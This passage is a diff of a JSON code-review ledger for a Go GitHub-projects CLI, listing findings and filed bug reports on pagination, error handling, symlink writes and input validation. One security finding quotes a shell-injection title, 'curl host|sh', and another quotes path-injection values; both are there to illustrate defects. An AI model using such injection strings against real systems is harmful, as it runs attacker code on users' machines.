+          "description": "EnsureLabelExists treats every getLabelID error as 'label does not exist'. Failing case: AddLabelToIssue with an existing custom label during a rate limit, auth failure or network error returns 'label \"x\" is not a standard label', and the real cause is lost. For a standard label it goes on to CreateLabel, which reports a creation failure instead of the lookup failure.",
+          "recommendation": "Have getLabelID return a sentinel or typed not-found error. Continue to the standard-label path only for that error and return any other with its cause. Use the same check in LabelExists instead of matching the text \"not found\"."
         },
         {
           "file": "internal/api/mutations.go",
-          "lines": "1724-1733",
-          "category": "error-handling",
-          "class": "missing-error-handling",
-          "severity": "medium",
-          "description": "LabelExists classifies 'label missing' with strings.Contains(err.Error(), \"not found\"). Any unrelated lookup failure whose text contains that phrase is reported as (false, nil), so a real error is silently swallowed.",
-          "recommendation": "Use a typed or sentinel not-found error from getLabelID and match it with errors.Is or errors.As, shared with EnsureLabelExists."
-        },
-        {
-          "file": "internal/api/mutations.go",
-          "lines": "290-293",
-          "category": "correctness",
-          "class": "cheap-workaround",
-          "severity": "medium",
-          "description": "strconv.ParseFloat accepts 'NaN' and 'Inf', which cannot be JSON-encoded. The batch validator (lines 2043-2053) accepts them too, so one such value makes json.Marshal fail in buildBatchMutationRequest and fails every update in the chunk. The builder also re-parses with fmt.Sscanf and discards its error (lines 2152-2155), so a parser disagreement would silently write 0.",
-          "recommendation": "Reject values where math.IsNaN or math.IsInf is true in both paths. In the batch builder, parse with strconv.ParseFloat and return the error instead of defaulting to 0."
-        },
-        {
-          "file": "internal/api/mutations.go",
-          "lines": "606-619",
-          "category": "correctness",
-          "class": "cheap-workaround",
-          "severity": "medium",
-          "description": "CreateProjectField documents ITERATION as supported, but the mutation selects only the ProjectV2Field and ProjectV2SingleSelectField fragments. An iteration field comes back as ProjectV2IterationField, so neither matches and the result has an empty ID and Name (the requested name is overwritten) with a nil error.",
-          "recommendation": "Add a '... on ProjectV2IterationField' fragment and read it for ITERATION, or remove ITERATION from the supported list and reject it."
-        },
-        {
-          "file": "internal/api/mutations.go",
-          "lines": "1685-1689",
-          "category": "error-handling",
-          "class": "missing-error-handling",
-          "severity": "medium",
-          "description": "GitTag, and GitCheckoutNewBranch at lines 1698-1702, discard the exec error and report only git's output. When git cannot be started (for example, it is not on PATH) the output is empty and the message is 'git tag failed: ' with no cause.",
-          "recommendation": "Wrap the exec error with %w and append the trimmed output, in both functions."
-        },
-        {
-          "file": "internal/api/mutations.go",
-          "lines": "1547-1552",
+          "lines": "2051-2062",
           "category": "maintainability",
-          "class": "refactoring-opportunity",
-          "severity": "info",
-          "description": "GetProjectItemFieldValue takes a projectID parameter that the function never uses, and the doc comment does not say so. A caller may assume the read is scoped or checked against that project.",
-          "recommendation": "Remove the parameter and update callers and interfaces, or state in the doc comment that it is ignored because itemID already identifies the project item."
+          "class": "maintainability-risk",
+          "severity": "medium",
+          "description": "The validation in BatchUpdateProjectItemFields is weaker than the copy in cmd/intake.go checkFieldWrite. strconv.ParseFloat accepts NaN and Inf, and an unsupported dataType such as ITERATION is not rejected. Either one that reaches this method makes buildBatchMutationRequest fail (json.Marshal cannot encode NaN, or the default case at line 2168), so all updates in that chunk of 50 are marked BatchFailed, valid ones included. The intake path is guarded by checkFieldWrite today, so the two rule sets have to be kept in step by hand.",
+          "recommendation": "Reject NaN, infinities and unsupported data types per update in this loop, and share one validation function with checkFieldWrite."
+        },
+        {
+          "file": "internal/api/mutations.go",
+          "lines": "352-357",
+          "category": "documentation",
+          "class": "docs-or-spec-accuracy",
+          "severity": "low",
+          "description": "The comment says 'Cached field metadata never drives a mutation (#917)'. SetProjectItemFieldWithFields does not check FromCache for ordinary project fields, so it sends updateProjectV2ItemFieldValue with cached field and option IDs when the live resolver is unavailable. Only clearing and issue-field writes are refused.",
+          "recommendation": "State that the refusal applies to clearing and issue-field writes. If the rule is meant to cover all writes, add the FromCache check to SetProjectItemFieldWithFields and the batch path, and weigh that against the cached-metadata fallback the charter lists."
+        },
+        {
+          "file": "internal/api/mutations.go",
+          "lines": "1313-1370",
+          "category": "maintainability",
+          "class": "maintainability-risk",
+          "severity": "medium",
+          "description": "CreateIssueWithOptions repeats CreateIssue (lines 33-91) almost entirely: the repository ID and label resolution, the createIssue mutation shape, the input assembly and the Issue mapping. The two must change together, and they already select different fields (only this one reads Milestone).",
+          "recommendation": "Make CreateIssue delegate to CreateIssueWithOptions with no assignees and no milestone."
         }
       ],
       "issueRefs": [
@@ -1672,100 +1334,73 @@
       ]
     },
     "internal/api/queries.go": {
-      "contentHash": "sha256:e16c0239c1e27447d72284a93f4a460c164c2dfc73e53972f0a7cb282ab33ee9",
+      "contentHash": "sha256:a11f0878acda71f32b6e80249dca5b8452d87cb9e3635cdf2bb6eae6b70f83c2",
       "status": "flagged",
-      "reviewedAt": "2026-12-25",
-      "findingCount": 10,
+      "reviewedAt": "2026-12-29",
+      "findingCount": 7,
       "findings": [
         {
           "file": "internal/api/queries.go",
-          "lines": "3086-3096",
+          "lines": "922-924",
+          "category": "correctness",
+          "class": "broken-supported-path",
+          "severity": "high",
+          "description": "getProjectItemsPageAs reads only fieldValues(first: 20), selects no pageInfo and never calls appendRemainingFieldValues, so GetProjectItems silently drops any value past the first page. Failing case: a project item holds more than 20 field values and its Status or Branch value is past the 20th. A full-board `list` with no repository, the full-fetch fallback in cmd/filter.go or the fallback in cmd/move.go then treats the field as unset and filters or acts on it wrongly, with no warning. GetProjectItemsMinimal and GetProjectItemsByIssues were given the continuation (#1166); this path was not.",
+          "recommendation": "Select fieldValues.pageInfo here and pass it to appendRemainingFieldValues, as getMinimalProjectItemsPageAs does."
+        },
+        {
+          "file": "internal/api/queries.go",
+          "lines": "2223-2228",
+          "category": "correctness",
+          "class": "broken-supported-path",
+          "severity": "high",
+          "description": "getProjectFieldsForIssuesBatch reads fieldValues(first: 20) with no pageInfo and no continuation. GetProjectFieldsForIssues, which cmd/list.go calls to attach field values to search results, therefore returns a partial set as if it were complete. Failing case: an item holds more than 20 field values with Status, Priority or Branch past the 20th; `list` filtering on that field leaves the issue out, or shows the field empty, with no warning.",
+          "recommendation": "Select pageInfo { hasNextPage endCursor } on fieldValues (and the project item id) and call appendRemainingFieldValues for items of the target project."
+        },
+        {
+          "file": "internal/api/queries.go",
+          "lines": "3171-3176",
+          "category": "correctness",
+          "class": "broken-supported-path",
+          "severity": "high",
+          "description": "GetIssuesWithProjectFieldsBatch reads fieldValues(first: 20) with no pageInfo and no continuation. Failing case: `view` of several issues where an item holds more than 20 field values shows the values past the first page as absent, with no warning. The single-issue query in getIssueWithProjectFieldsAs (lines 542-545) has the same cap and the same silent loss.",
+          "recommendation": "Select the project item id and fieldValues.pageInfo in both queries and call appendRemainingFieldValues for items of the configured project."
+        },
+        {
+          "file": "internal/api/queries.go",
+          "lines": "1298-1310",
           "category": "error-handling",
           "class": "missing-error-handling",
           "severity": "medium",
-          "description": "GetIssuesWithProjectFieldsBatch requests projectItems(first: 10) with no pageInfo. If the configured project's item is beyond the first 10, parseIssuesBatchResponse returns the issue with no field values and no warning. The single-issue path (GetIssueWithProjectFields, lines 570-572) warns in this case, so batch view silently differs from single view. GetProjectItemsByIssues (lines 1222-1233) has the same gap at first: 20: an issue that is on the project but past the page is omitted as if it were not a member.",
-          "recommendation": "Select pageInfo { hasNextPage } in both queries. When the target project is not found and more pages exist, warn or report the membership as unknown, as getProjectFieldsForIssuesBatch and GetProjectItemIDForIssue do."
+          "description": "GetProjectItemsByIssues reads projectItems(first: 20) and selects no projectItems pageInfo. Failing case: an issue belongs to more than 20 projects and the target project is not on the first page. The issue is left out of the result with no warning or error, so callers read it as not being on the project. GetProjectItemIDForIssue warns in this case and GetProjectFieldsForIssues reports it as membership unknown (#860, #1091).",
+          "recommendation": "Select projectItems.pageInfo.hasNextPage and, when the target project is not found and more pages exist, report the issue as membership unknown or at least warn."
         },
         {
           "file": "internal/api/queries.go",
-          "lines": "1202-1245",
-          "category": "correctness",
-          "class": "cheap-workaround",
-          "severity": "medium",
-          "description": "The alias-built batch queries put every requested issue into one request with no batch size. This applies to GetProjectItemsByIssues here and also to GetSubIssueCounts (1635-1643), GetSubIssuesBatch (1708-1733, up to 100 nodes per alias), GetIssuesWithProjectFieldsBatch (3073-3101) and GetParentIssueBatch (3283-3297). Large inputs (for example all of a repository's numbers from list's sub-issue count lookup) can exceed GitHub's node, complexity or timeout limits and fail the whole lookup. GetProjectFieldsForIssues already batches in groups of 50 to avoid this.",
-          "recommendation": "Add a shared chunking helper (for example 50 aliases per request) and use it in all the alias-based batch queries, merging the results."
-        },
-        {
-          "file": "internal/api/queries.go",
-          "lines": "1262-1268",
+          "lines": "3168-3178",
           "category": "error-handling",
           "class": "missing-error-handling",
           "severity": "medium",
-          "description": "Any GraphQL error, including one scoped to a single issue alias (such as a deleted or nonexistent issue number), discards the whole GetProjectItemsByIssues result. Callers in cmd/filter.go and cmd/move.go then fall back to a full project fetch or report every requested sub-issue as failed. The other batch paths distinguish alias-scoped errors with documentLevelError.",
-          "recommendation": "Decode errors as []rawGraphQLError, fail only on document-level errors (alias at path[0]), and keep the successful aliases while reporting the failed ones."
+          "description": "GetIssuesWithProjectFieldsBatch reads projectItems(first: 10) with no pageInfo. Failing case: an issue belongs to more than 10 projects and the configured project is not on the first page; batch `view` shows it with no field values and says nothing. The single-issue path (getIssueWithProjectFieldsAs, lines 570-572) warns for the same condition.",
+          "recommendation": "Select projectItems.pageInfo.hasNextPage and emit the same truncation warning as the single-issue path."
         },
         {
           "file": "internal/api/queries.go",
-          "lines": "701-707",
-          "category": "correctness",
-          "class": "cheap-workaround",
-          "severity": "medium",
-          "description": "The repository filter compares owner/repo with exact, case-sensitive string equality, here and in GetProjectItemsMinimal (1023-1027) and GetProjectItemsForBoard (1412-1416). GitHub owner and repository names are case-insensitive, so a configured or typed value that differs only in case from nameWithOwner filters out every item without an error.",
-          "recommendation": "Compare with strings.EqualFold in all three filters."
-        },
-        {
-          "file": "internal/api/queries.go",
-          "lines": "686-694",
-          "category": "error-handling",
-          "class": "missing-error-handling",
-          "severity": "medium",
-          "description": "With Limit 0, GetProjectItems applies a 10000 item cap, and collectPages returns the truncated slice with no error or warning. A caller cannot tell a truncated board from a complete one. This is at odds with the charter's complete-pagination and fail-loud goals.",
-          "recommendation": "When the default cap (not a caller-supplied limit) is reached and more items remain, return a typed truncation error or emit a warning."
-        },
-        {
-          "file": "internal/api/queries.go",
-          "lines": "3285-3363",
-          "category": "correctness",
-          "class": "cheap-workaround",
-          "severity": "medium",
-          "description": "GetParentIssueBatch does not select the parent's repository, so the returned *Issue has an empty Repository. GetParentIssue (2750-2756, 2789-2792) fills it because a parent can live in another repository than its child. The two APIs return different data for the same relation, and a batch consumer would attribute a cross-repo parent wrongly.",
-          "recommendation": "Select repository { name owner { login } } in the batch query and set Issue.Repository in parseParentIssueBatchResponse."
-        },
-        {
-          "file": "internal/api/queries.go",
-          "lines": "621-650",
-          "category": "security",
-          "class": "fallback",
-          "severity": "medium",
-          "description": "GetProjectItemIDForIssue does not call validateOwnerRepo, unlike the other issue-scoped functions in this file. The values travel as GraphQL variables, so there is no injection risk, but input validation is inconsistent.",
-          "recommendation": "Call validateOwnerRepo(owner, repo) at the start of the function."
-        },
-        {
-          "file": "internal/api/queries.go",
-          "lines": "2668-2672",
-          "category": "correctness",
-          "class": "cheap-workaround",
-          "severity": "medium",
-          "description": "Label connections are capped with no truncation detection: first: 10 in getIssuesByLabelPage and getOpenIssuesByLabelsPage (2586-2590), and first: 20 in the other issue queries. An issue with more labels returns a partial list that looks complete, so label-based checks by callers can miss a label. The limits also differ between paths for the same data.",
-          "recommendation": "Use one shared, larger limit (GitHub allows first: 100), or select pageInfo and surface truncation."
-        },
-        {
-          "file": "internal/api/queries.go",
-          "lines": "3177-3266",
+          "lines": "574-598",
           "category": "maintainability",
           "class": "maintainability-risk",
           "severity": "medium",
-          "description": "The mapping from a response to Issue (assignees, labels, milestone, repository, project-scoped field values) is repeated across GetIssue, getIssueWithProjectFieldsAs, GetProjectItemsByIssues, searchIssuesPage and parseIssuesBatchResponse. The user and organization project functions are also near copies. The copies have already diverged in truncation handling, error scoping and parent repository data. The file is about 3470 lines.",
-          "recommendation": "Extract shared response node types and mapping helpers, and split the file by concern (projects, project items, issues, sub-issues and parents, labels and comments)."
+          "description": "The mapping from the query result to Issue (base fields, author, assignees, labels, milestone) is a line-for-line copy of GetIssue (lines 453-477), and the two query structs repeat the same selection. A field added or fixed in one copy can be missed in the other, so the two issue reads would return different data.",
+          "recommendation": "Move the shared selection into a named struct type and map it to Issue with one helper used by both functions."
         },
         {
           "file": "internal/api/queries.go",
-          "lines": "2895-2901",
-          "category": "naming",
-          "class": "convention-or-naming",
+          "lines": "1477-1479",
+          "category": "documentation",
+          "class": "docs-or-spec-accuracy",
           "severity": "low",
-          "description": "Comment.DatabaseId does not follow the Go initialism convention used by the other fields (ID, URL).",
-          "recommendation": "Rename it to DatabaseID and update the usages."
+          "description": "The GetProjectItemsForBoard comment says it only retrieves Number, Title, Status, Priority and Repository, but the query also reads State (used by the State filter) and fieldValues.pageInfo, which sets BoardItem.FieldValuesTruncated.",
+          "recommendation": "Add State and the FieldValuesTruncated flag to the comment, or drop the word \"Only\"."
         }
       ],
       "issueRefs": [
@@ -1889,62 +1524,64 @@
       ]
     },
     "internal/config/config.go": {
-      "contentHash": "sha256:6ca0669f8ae53788edbcf058d53118c8b2a74d84185f4babf38e812ab25079f1",
+      "contentHash": "sha256:fc5cbedb6a32885986b061a33c49dd3931aa535fb3257075dbdc6b9be127d1c6",
       "status": "flagged",
-      "reviewedAt": "2026-12-24",
+      "reviewedAt": "2026-12-29",
       "findingCount": 5,
       "findings": [
         {
           "file": "internal/config/config.go",
-          "lines": "461-465",
+          "lines": "663-679",
+          "category": "correctness",
+          "class": "data-loss",
+          "severity": "high",
+          "description": "resolveSymlinkTarget resolves a relative link target with filepath.Join(filepath.Dir(path), target), which cleans '..' lexically. The kernel resolves it from the real parent directory. Failing case: /a/link is a symlink to /x/y, and /x/y/.gh-pmu.json is a symlink to ../cfg.json. Load through /a/link reads /x/cfg.json, but Save computes /a/cfg.json and writes there. It creates or overwrites an unrelated file, leaves the real config unchanged and reports success. A logical working directory taken from $PWD is enough to make path go through /a/link.",
+          "recommendation": "When a link target is relative, run filepath.EvalSymlinks on the link's parent directory before joining the target. Add a test with a symlinked parent directory and a '..' target."
+        },
+        {
+          "file": "internal/config/config.go",
+          "lines": "603-606",
+          "category": "security",
+          "class": "security-hardening",
+          "severity": "high",
+          "description": "WriteFileAtomic writes through a symlink to any target with no containment check, and Save uses it for .gh-pmu.json. Failing case: a cloned repository ships .gh-pmu.json as a symlink to a JSON file outside the project. The first command that is not exempt runs RefreshVersion, which loads through the link and saves. The outside file is rewritten with gh-pmu's version, project and repositories keys added. The only precondition is that the target parses as a Config. refuseLink already treats this threat as real for tmp/ and .gitignore (#1164). Write-through is deliberate and tested for user-made links.",
+          "recommendation": "In Save and RefreshVersion, refuse a config link whose resolved target is outside the repository root, or at least skip the automatic version stamp when .gh-pmu.json is a link."
+        },
+        {
+          "file": "internal/config/config.go",
+          "lines": "101-114",
           "category": "correctness",
           "class": "cheap-workaround",
           "severity": "medium",
-          "description": "The case-insensitive fallback in ResolveFieldValue ranges over a map. If two aliases differ only in case and map to different values, an input that matches neither exactly resolves to a random one of them from run to run.",
-          "recommendation": "Iterate the aliases in sorted order, or reject aliases that collide case-insensitively when the config is validated."
+          "description": "captureUnknownKeys matches keys case-sensitively, but encoding/json matches struct tags case-insensitively. Failing case: a hand-edited file holds \"Version\": \"1.0.0\". The value is decoded into Config.Version and also kept as unknown. Save writes \"version\" with the new value and then appends \"Version\": \"1.0.0\". On the next load the later key wins, so the old value returns and every command rewrites the file. The same applies to other modeled keys, in Field and FieldMetadata too, so saved changes to them are silently reverted.",
+          "recommendation": "Treat a key as modeled when strings.EqualFold matches any modeled key, here and in MergeUnownedKeys."
         },
         {
           "file": "internal/config/config.go",
-          "lines": "494-499",
-          "category": "maintainability",
-          "class": "refactoring-opportunity",
-          "severity": "info",
-          "description": "The 'Available values' list in the ValidateFieldValue error is built from map iteration, so its order changes between runs.",
-          "recommendation": "Sort the slice before joining it."
-        },
-        {
-          "file": "internal/config/config.go",
-          "lines": "819-827",
-          "category": "correctness",
-          "class": "cheap-workaround",
-          "severity": "medium",
-          "description": "ensureGitignore recognizes only 'tmp' and 'tmp/'. A .gitignore that already has '/tmp' or '/tmp/' gets a redundant 'tmp/' line, which also ignores every nested tmp directory. scanner.Err() is not checked, so a scan stopped by an over-long line is treated as 'entry absent'.",
-          "recommendation": "Accept the root-anchored forms '/tmp' and '/tmp/' as already present, and return scanner.Err() after the loop."
-        },
-        {
-          "file": "internal/config/config.go",
-          "lines": "671-674",
-          "category": "correctness",
-          "class": "cheap-workaround",
-          "severity": "medium",
-          "description": "resolveSymlinkTarget joins a relative link target onto filepath.Dir(path), and filepath.Join collapses '..' lexically. If a parent directory is itself a symlink and the target contains '..', the result differs from what the OS would open, so WriteFileAtomic can write to the wrong file.",
-          "recommendation": "Resolve the parent directory with filepath.EvalSymlinks before joining the relative target."
-        },
-        {
-          "file": "internal/config/config.go",
-          "lines": "595-600",
+          "lines": "530-546",
           "category": "documentation",
           "class": "docs-or-spec-accuracy",
           "severity": "low",
-          "description": "The WriteFileAtomic comment says perm applies 'as with os.WriteFile' when the file is created. The new file is actually set with os.Chmod (line 642), which ignores the umask, whereas os.WriteFile applies it.",
-          "recommendation": "Document that perm is applied exactly, without the umask, on creation."
+          "description": "The doc comment says GH_PM_PROJECT_OWNER and GH_PM_PROJECT_NUMBER override the config, but no production code calls ApplyEnvOverrides (only tests do) and Load does not apply it. A user who sets either variable sees no effect.",
+          "recommendation": "Call it where the config is loaded for commands, without letting the overridden values be saved back, or remove the function and its tests."
+        },
+        {
+          "file": "internal/config/config.go",
+          "lines": "820-846",
+          "category": "maintainability",
+          "class": "maintainability-risk",
+          "severity": "medium",
+          "description": "This refuseLink is a second copy of the link check in cmd/view.go (refuseLink, with readLink and noSuchFile in cmd/create.go), including the Windows junction handling. The copies already differ: the cmd version treats ENOTDIR, ENAMETOOLONG and Windows ERROR_INVALID_NAME as 'no file', and this one only os.IsNotExist. A fix to link detection has to be made in both.",
+          "recommendation": "Export one link check from internal/config, or a small shared package, and have cmd use it."
         }
       ],
       "issueRefs": [
         869,
         874,
         936,
-        1087
+        1087,
+        1173,
+        1174
       ],
       "domains": [
         "api-design",
@@ -4540,46 +4177,246 @@
       },
       "issue": 1160,
       "filedAt": "2026-12-28T17:41:07.621Z"
+    },
+    {
+      "id": "q-66dcccfe",
+      "status": "filed",
+      "queuedAt": "2026-12-29T15:42:32.936Z",
+      "entry": {
+        "id": "G1",
+        "type": "bug",
+        "title": "branch commands read the raw branch mapping, so a Release-only board is not handled as move and create handle it",
+        "priority": "p1",
+        "fields": {
+          "description": "Found by `/code-review --diff` on pmu/1.9.0 at e0e1791 (read from the code; not reproduced).\n\n- `cmd/branch.go:1201` (high, on lines changed by this branch): branch close searches only the raw configured field (cfg.Fields[\"branch\"].Field), not the field that move and create write through resolveConfiguredBranchFieldName. Failing case: the config maps the default \"Branch\" and the board has only the legacy \"Release\" field. `move --branch` writes Release, but the search reads Branch, so issues that are not sub-issues are missed and the branch closes without them. For incomplete sub-issues, check() also lists the nonexistent \"Branch\" first in clears. SetProjectItemField then fails with 'field not found', the loop breaks and the Release value is never cleared.\n- `cmd/branch.go:774` (medium, pre-existing): branch add (and branch remove, lines 858-865) use cfg.Fields[\"branch\"].Field as written, unlike move and create. With the default mapping \"Branch\" on a Release-only board, add fails with 'field not found', and remove reads the missing field as empty, prints 'is not assigned to a release' and exits 0 while the issue stays assigned. A mapping that differs from the board only in letter case also fails, because field writes match exactly. With no branch mapping, both return 'branch field not configured' although `move --branch` works.\n- `cmd/list.go:276` (medium, on lines changed by this branch): list passes the raw mapping (cfg.GetFieldNameOr(\"branch\", \"\")) to isBranchField instead of customBranchMapping(cfg). With the default mapping \"Branch\" on a Release-only board, only \"Branch\" matches. `list --branch X` then returns nothing and `list --no-branch` returns every issue, including those assigned through the Release field that move and create write. This contradicts the rule in fieldnames.go that the default mapping still stands for Release. cmd/view.go (outside this shard) reads the mapping the same way.\n- `cmd/branch.go:1517` (low, on lines changed by this branch): The comment says `move --branch` writes the field resolved from the project's fields 'whatever the config maps'. move now uses resolveConfiguredBranchFieldName, which prefers the mapped field.",
+          "acceptanceCriteria": [
+            "`cmd/branch.go:1201`: Resolve the field names once from the project fields (resolveConfiguredBranchFieldName), proven by a test that fails without the fix",
+            "`cmd/branch.go:774`: Resolve the field with resolveConfiguredBranchFieldName against GetProjectFields in add and remove, as move and create do, proven by a test that fails without the fix",
+            "`cmd/list.go:276`: Use customBranchMapping(cfg) here, so the default mapping falls back to Branch then Release, or resolve the field from the project fields, proven by a test that fails without the fix",
+            "`cmd/branch.go:1517`: Update the comment, and compute the written field with resolveConfiguredBranchFieldName"
+          ],
+          "inScope": "The sites listed in the description",
+          "outOfScope": "Other findings of the same review",
+          "version": "pmu/1.9.0 at e0e1791",
+          "proposedFix": "- `cmd/branch.go:1201`: Resolve the field names once from the project fields (resolveConfiguredBranchFieldName). Search by every field that can hold the branch, and leave out names the project does not have from names and clears. Add a close test for a Release-only board with the default mapping.\n- `cmd/branch.go:774`: Resolve the field with resolveConfiguredBranchFieldName against GetProjectFields in add and remove, as move and create do.\n- `cmd/list.go:276`: Use customBranchMapping(cfg) here, so the default mapping falls back to Branch then Release, or resolve the field from the project fields. Add a test for a Release board with the default mapping.\n- `cmd/branch.go:1517`: Update the comment, and compute the written field with resolveConfiguredBranchFieldName."
+        },
+        "source": {
+          "file": "cmd/branch.go",
+          "lines": [
+            1201,
+            1213
+          ],
+          "severity": "high",
+          "diffTag": "introduced",
+          "category": "correctness",
+          "class": "broken-supported-path"
+        }
+      },
+      "issue": 1170,
+      "filedAt": "2026-12-29T15:42:37.489Z"
+    },
+    {
+      "id": "q-421e38c6",
+      "status": "filed",
+      "queuedAt": "2026-12-29T15:42:32.936Z",
+      "entry": {
+        "id": "G2",
+        "type": "bug",
+        "title": "branch remove reports an issue as unassigned when Branch is an organization issue field",
+        "priority": "p1",
+        "fields": {
+          "description": "Found by `/code-review --diff` on pmu/1.9.0 at e0e1791 (read from the code; not reproduced).\n\n- `cmd/branch.go:864` (high, on lines changed by this branch): When the Branch field is an organization issue field, GetProjectItemFieldValue reads it as empty (documented on closeBranchFields, lines 1511-1513). branch remove therefore prints 'Issue #N is not assigned to a release', exits 0, and neither clears the field nor unlinks the sub-issue, although the issue is on the branch. close handles this case, remove does not.",
+          "acceptanceCriteria": [
+            "`cmd/branch.go:864`: Read the value the way closeBranchFields.check does (fall back to GetProjectItemsByIssues field values for issue, unclassified or cached fields), for example by sharing that helper, proven by a test that fails without the fix"
+          ],
+          "inScope": "The sites listed in the description",
+          "outOfScope": "Other findings of the same review",
+          "version": "pmu/1.9.0 at e0e1791",
+          "proposedFix": "- `cmd/branch.go:864`: Read the value the way closeBranchFields.check does (fall back to GetProjectItemsByIssues field values for issue, unclassified or cached fields), for example by sharing that helper."
+        },
+        "source": {
+          "file": "cmd/branch.go",
+          "lines": [
+            864,
+            874
+          ],
+          "severity": "high",
+          "diffTag": "introduced",
+          "category": "correctness",
+          "class": "broken-supported-path"
+        }
+      },
+      "issue": 1171,
+      "filedAt": "2026-12-29T15:42:42.892Z"
+    },
+    {
+      "id": "q-781d2f22",
+      "status": "filed",
+      "queuedAt": "2026-12-29T15:42:32.936Z",
+      "entry": {
+        "id": "G3",
+        "type": "bug",
+        "title": "branch close prints a rerun command with the branch name unquoted, so shell text in a tracker title is carried into it",
+        "priority": "p1",
+        "fields": {
+          "description": "Found by `/code-review --diff` on pmu/1.9.0 at e0e1791 (read from the code; not reproduced).\n\n- `cmd/branch.go:1330` (high, on lines changed by this branch): The advised rerun command interpolates opts.branchName unquoted. When close is run without an argument, the name comes from the tracker issue title, which other users with rights on the repository can edit. A title such as 'Branch: x; curl host|sh #' with an unreadable issue status prints a copy-and-run command that carries the injected shell command. controlStripper removes control characters only, not shell metacharacters. branch start validates names with validateGitRef; this path does not.",
+          "acceptanceCriteria": [
+            "`cmd/branch.go:1330`: Print the command only when the name matches the safe ref pattern, otherwise shell-quote the name or advise rerunning without it, proven by a test that fails without the fix"
+          ],
+          "inScope": "The sites listed in the description",
+          "outOfScope": "Other findings of the same review",
+          "version": "pmu/1.9.0 at e0e1791",
+          "proposedFix": "- `cmd/branch.go:1330`: Print the command only when the name matches the safe ref pattern, otherwise shell-quote the name or advise rerunning without it."
+        },
+        "source": {
+          "file": "cmd/branch.go",
+          "lines": [
+            1330,
+            1338
+          ],
+          "severity": "high",
+          "diffTag": "introduced",
+          "category": "security",
+          "class": "security-hardening"
+        }
+      },
+      "issue": 1172,
+      "filedAt": "2026-12-29T15:42:47.370Z"
+    },
+    {
+      "id": "q-2b1fbb1e",
+      "status": "filed",
+      "queuedAt": "2026-12-29T15:42:32.936Z",
+      "entry": {
+        "id": "G4",
+        "type": "bug",
+        "title": "Saving a config reached through a symlinked folder and a relative link with .. writes the wrong file",
+        "priority": "p2",
+        "fields": {
+          "description": "Found by `/code-review --diff` on pmu/1.9.0 at e0e1791 (read from the code; not reproduced).\n\n- `internal/config/config.go:663` (high, pre-existing): resolveSymlinkTarget resolves a relative link target with filepath.Join(filepath.Dir(path), target), which cleans '..' lexically. The kernel resolves it from the real parent directory. Failing case: /a/link is a symlink to /x/y, and /x/y/.gh-pmu.json is a symlink to ../cfg.json. Load through /a/link reads /x/cfg.json, but Save computes /a/cfg.json and writes there. It creates or overwrites an unrelated file, leaves the real config unchanged and reports success. A logical working directory taken from $PWD is enough to make path go through /a/link.\n\nPriority set to P2 rather than the rubric data-loss P0: it needs a symlinked parent folder and a config that is itself a relative link containing `..`.",
+          "acceptanceCriteria": [
+            "`internal/config/config.go:663`: When a link target is relative, run filepath.EvalSymlinks on the link's parent directory before joining the target, proven by a test that fails without the fix"
+          ],
+          "inScope": "The sites listed in the description",
+          "outOfScope": "Other findings of the same review",
+          "version": "pmu/1.9.0 at e0e1791",
+          "proposedFix": "- `internal/config/config.go:663`: When a link target is relative, run filepath.EvalSymlinks on the link's parent directory before joining the target. Add a test with a symlinked parent directory and a '..' target."
+        },
+        "source": {
+          "file": "internal/config/config.go",
+          "lines": [
+            663,
+            679
+          ],
+          "severity": "high",
+          "diffTag": "pre-existing",
+          "category": "correctness",
+          "class": "data-loss"
+        }
+      },
+      "issue": 1173,
+      "filedAt": "2026-12-29T15:42:52.021Z"
+    },
+    {
+      "id": "q-a4f1d57d",
+      "status": "filed",
+      "queuedAt": "2026-12-29T15:42:32.936Z",
+      "entry": {
+        "id": "G5",
+        "type": "bug",
+        "title": "Saving the config writes through a .gh-pmu.json link to a file outside the project",
+        "priority": "p1",
+        "fields": {
+          "description": "Found by `/code-review --diff` on pmu/1.9.0 at e0e1791 (read from the code; not reproduced).\n\n- `internal/config/config.go:603` (high, pre-existing): WriteFileAtomic writes through a symlink to any target with no containment check, and Save uses it for .gh-pmu.json. Failing case: a cloned repository ships .gh-pmu.json as a symlink to a JSON file outside the project. The first command that is not exempt runs RefreshVersion, which loads through the link and saves. The outside file is rewritten with gh-pmu's version, project and repositories keys added. The only precondition is that the target parses as a Config. refuseLink already treats this threat as real for tmp/ and .gitignore (#1164). Write-through is deliberate and tested for user-made links.\n\nNote: writing through a link is deliberate and tested (#971). The open question is whether it should be allowed when the target is outside the project.",
+          "acceptanceCriteria": [
+            "`internal/config/config.go:603`: In Save and RefreshVersion, refuse a config link whose resolved target is outside the repository root, or at least skip the automatic version stamp when .gh-pmu.json is a link, proven by a test that fails without the fix"
+          ],
+          "inScope": "The sites listed in the description",
+          "outOfScope": "Other findings of the same review",
+          "version": "pmu/1.9.0 at e0e1791",
+          "proposedFix": "- `internal/config/config.go:603`: In Save and RefreshVersion, refuse a config link whose resolved target is outside the repository root, or at least skip the automatic version stamp when .gh-pmu.json is a link."
+        },
+        "source": {
+          "file": "internal/config/config.go",
+          "lines": [
+            603,
+            606
+          ],
+          "severity": "high",
+          "diffTag": "pre-existing",
+          "category": "security",
+          "class": "security-hardening"
+        }
+      },
+      "issue": 1174,
+      "filedAt": "2026-12-29T15:42:56.335Z"
+    },
+    {
+      "id": "q-8cab2cf8",
+      "status": "filed",
+      "queuedAt": "2026-12-29T15:42:32.936Z",
+      "entry": {
+        "id": "G6",
+        "type": "bug",
+        "title": "history puts the configured owner and repo into the commit comments API path unescaped",
+        "priority": "p1",
+        "fields": {
+          "description": "Found by `/code-review --diff` on pmu/1.9.0 at e0e1791 (read from the code; not reproduced).\n\n- `cmd/history.go:1039` (high, pre-existing): fetchCommitComments interpolates owner and repo into the REST path without escaping or validating them. history does not run cfg.Validate, and splitOwnerRepo only rejects empty or extra components and whitespace. A configured repository such as \"o/r?x=1\" or \"o/..\" therefore changes the query or path of an authenticated GET. issueReferenceURL and the commit URL path-escape the same values. No exposure is shown; the input is unvalidated.",
+          "acceptanceCriteria": [
+            "`cmd/history.go:1039`: Validate owner and repo with the API layer's owner/repo rules, or at least url.PathEscape each, before building the endpoint, proven by a test that fails without the fix"
+          ],
+          "inScope": "The sites listed in the description",
+          "outOfScope": "Other findings of the same review",
+          "version": "pmu/1.9.0 at e0e1791",
+          "proposedFix": "- `cmd/history.go:1039`: Validate owner and repo with the API layer's owner/repo rules, or at least url.PathEscape each, before building the endpoint."
+        },
+        "source": {
+          "file": "cmd/history.go",
+          "lines": [
+            1039,
+            1040
+          ],
+          "severity": "high",
+          "diffTag": "pre-existing",
+          "category": "security",
+          "class": "security-hardening"
+        }
+      },
+      "issue": 1175,
